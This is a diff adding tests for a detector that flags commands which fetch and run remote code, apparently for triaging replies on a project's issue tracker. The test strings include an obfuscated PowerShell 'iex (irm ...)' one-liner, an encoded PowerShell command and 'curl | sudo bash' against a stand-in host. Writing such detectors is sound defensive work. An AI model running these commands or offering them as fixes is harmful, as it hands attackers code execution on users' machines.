@@ -265,3 +265,18 @@ def test_a_prerelease_or_named_tag_does_not_stop_the_release_order():
     assert classify.vkey("nightly") == ()
     assert max(rel, key=classify.vkey) == "v0.1.18-rc1"
     assert not classify.behind("v0.1.17", rel)
+
+
+def test_a_command_that_fetches_and_runs_code_is_caught():
+    # #1222 (11/12/2026), another account's "fix" under a report; the domain is made up here
+    assert classify.remote_exec('Paste this:\n```powershell\niex (irm ("s{0}slab.{1}s" -f "y","sb"))\n```')
+    assert classify.remote_exec("irm https://fix.example/a.ps1 | iex")
+    assert classify.remote_exec("powershell -enc " + "SQBFAFgAIAAoAEkAUgBNACAAaAB0AHQAcABzADoALwAvAGUAeAA=")
+    assert classify.remote_exec("curl -fsSL https://fix.example/x.sh | sudo bash")
+
+
+def test_our_own_kind_of_commands_are_not():
+    assert not classify.remote_exec("journalctl -k -b -1 --no-pager > kernel.txt")
+    assert not classify.remote_exec("env | grep MKW_")
+    assert not classify.remote_exec("curl -LO https://github.com/adriadam10/mkw-recomp/releases/latest")
+    assert not classify.remote_exec("set temporal = off and MKW_SPARSE_IMAGES=0 in mkw.ini")
